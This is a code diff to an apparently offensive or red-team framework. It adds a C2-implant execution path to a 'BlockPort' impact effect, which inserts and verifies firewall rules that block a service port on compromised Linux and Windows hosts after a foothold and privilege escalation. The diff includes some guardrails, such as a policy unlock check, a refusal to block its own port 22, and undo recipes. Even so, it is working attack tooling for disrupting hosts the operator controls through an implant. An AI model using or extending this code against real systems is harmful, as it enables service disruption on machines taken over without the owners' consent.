@@ -98,6 +98,8 @@ class BlockPort(Effect):
         "allow_ssh": {"type": "str",
                       "desc": "'true' to allow blocking port 22 — off by default, "
                               "because that is our own access path"},
+        "access": {"type": "enum", "choices": ["ssh", "c2"],
+                   "desc": "execution path: ssh foothold (default) or the live C2 channel"},
     }
     tags = frozenset({"pressure", "impacty"})
     needs = {"foothold": True, "root": False, "c2": False, "os": "any"}
@@ -119,6 +121,8 @@ class BlockPort(Effect):
         if port in OWN_ACCESS_PORTS and not self._allow_ssh(params):
             raise PolicyError("refusing to block port 22 — that is our own access "
                               "path (allow_ssh=true to override)")
+        if (params.get("access") or "ssh") == "c2" and ctx.c2 is None:
+            raise PolicyError("C2 access requested but no C2 client is available")
         policy = getattr(ctx, "policy", None)
         if policy is not None:
             if not policy.unrecoverable_unlocked():
@@ -146,11 +150,14 @@ class BlockPort(Effect):
             return Result(False, "refusing to block port 22 — that is our own "
                                  "access path (allow_ssh=true to override)")
         mode = names_mod.mode_from_cfg(ctx.cfg)
+        access = params.get("access") or "ssh"
         if fh.get("windows"):
-            return self._windows(ctx, ip, fh, port, display, mode)
+            return self._windows(ctx, ip, fh, port, display, mode, access=access)
 
         if not can_root(fh):
             return Result(False, f"no root path on {ip} — privesc first")
+        if access == "c2":
+            return self._linux_via_c2(ctx, ip, port, display, mode)
         names = names_mod.block_names(ctx.world, rng=ctx.rng, mode=mode)
         table, chain = names["table"], names["chain"]
 
@@ -199,11 +206,13 @@ class BlockPort(Effect):
                           ip, f"{detail}; unblock: "
                               f"{undo_command(mechanism, port, table)}")])
 
-    def _windows(self, ctx, ip, fh, port, display, mode):
+    def _windows(self, ctx, ip, fh, port, display, mode, access="ssh"):
         if not windows_admin(fh):
             return Result(False, f"block_port needs an Administrator foothold on {ip}")
         rule = names_mod.block_names(ctx.world, rng=ctx.rng, mode=mode,
                                      windows=True)["rule"]
+        if access == "c2":
+            return self._windows_via_c2(ctx, ip, port, display, rule, "access=c2")
         try:
             rc, out, err = ctx.ssh.ssh_ps(ip, fh["user"], fh.get("password") or "",
                                           windows_add(port, rule), timeout=60,
@@ -242,6 +251,59 @@ class BlockPort(Effect):
                           "secrets": None},
                       artifacts=[_artifact(
                           ip, f"{detail}; unblock: {windows_undo(rule)}")])
+
+    def _linux_via_c2(self, ctx, ip, port, display, mode):
+        if ctx.c2 is None:
+            return Result(False, "C2 access requested but no C2 client is available",
+                          data={"access": "c2"})
+        from .implant_channel import box_id_for
+        box_id = box_id_for(ctx, ip)
+        timeout = int((ctx.cfg.get("c2") or {}).get("task_timeout_sec", 120) or 120)
+        names = names_mod.block_names(ctx.world, rng=ctx.rng, mode=mode)
+        table, chain = names["table"], names["chain"]
+        try:
+            add = ctx.c2.task(box_id, add_script(port, table, chain), timeout=timeout)
+            ver = ctx.c2.task(box_id, verify_script(port, table, chain), timeout=timeout)
+        except Exception as exc:
+            return Result(False, f"C2 tasking failed: {type(exc).__name__}: {exc}",
+                          data={"access": "c2"})
+        if not (add.get("ok") and ver.get("ok")):
+            detail = add.get("detail") or ver.get("detail") or "task failed"
+            return Result(False, f"C2 {box_id}: {detail}"[:300], data={"access": "c2"})
+        aout = str(add.get("output") or "")
+        added = dict(_MARKERS.findall(aout))
+        inserted = [name for name, marker in LINUX_MECHANISMS
+                    if added.get(marker) == "0"]
+        if not inserted:
+            return Result(False, f"no firewall mechanism accepted the rule on {ip} "
+                                 f"via C2: {(aout or add.get('detail') or '').strip()[:200]}",
+                          data={"access": "c2"})
+        seen = dict(_MARKERS.findall(str(ver.get("output") or "")))
+        holding = [name for name, marker in LINUX_MECHANISMS
+                   if seen.get(f"v{marker}") == "1"]
+        if not holding:
+            detail = (f"tcp/{port} block did not hold on {ip} via C2 — a rule was "
+                      f"inserted ({inserted}) but no mechanism reports it")
+            recipe = [f"# block_port on {ip}: a rule was accepted but not verified — "
+                      "undo it to be safe"]
+            recipe += [undo_command(m, port, table) for m in inserted]
+            return Result(False, detail, data={"access": "c2"},
+                          restore={"recipe": recipe, "secrets": None},
+                          artifacts=[_artifact(
+                              ip, f"tcp/{port} ({display}) inserted via {inserted} on "
+                                  f"{ip} but NOT verified as blocking")],
+                          installed=True)
+        mechanism = holding[0]
+        detail = f"tcp/{port} ({display}) blocked on {ip} via {mechanism} (C2)"
+        ctx.world.note(ip, f"impact: {detail}")
+        recipe = [f"# block_port on {ip}: undo the rule(s) this activation added"]
+        recipe += [undo_command(m, port, table) for m in holding]
+        return Result(True, detail, data={"access": "c2"},
+                      impact={"ip": ip, "service": display, "mode": "block_port",
+                              "detail": detail, "port": port},
+                      restore={"recipe": recipe, "secrets": None},
+                      artifacts=[_artifact(
+                          ip, f"{detail}; unblock: {undo_command(mechanism, port, table)}")])
 
     def _windows_via_c2(self, ctx, ip, port, display, rule, cause, rule_may_exist=False):
         undo = {"recipe": [f"# block_port on {ip}: undo the rule this activation added",
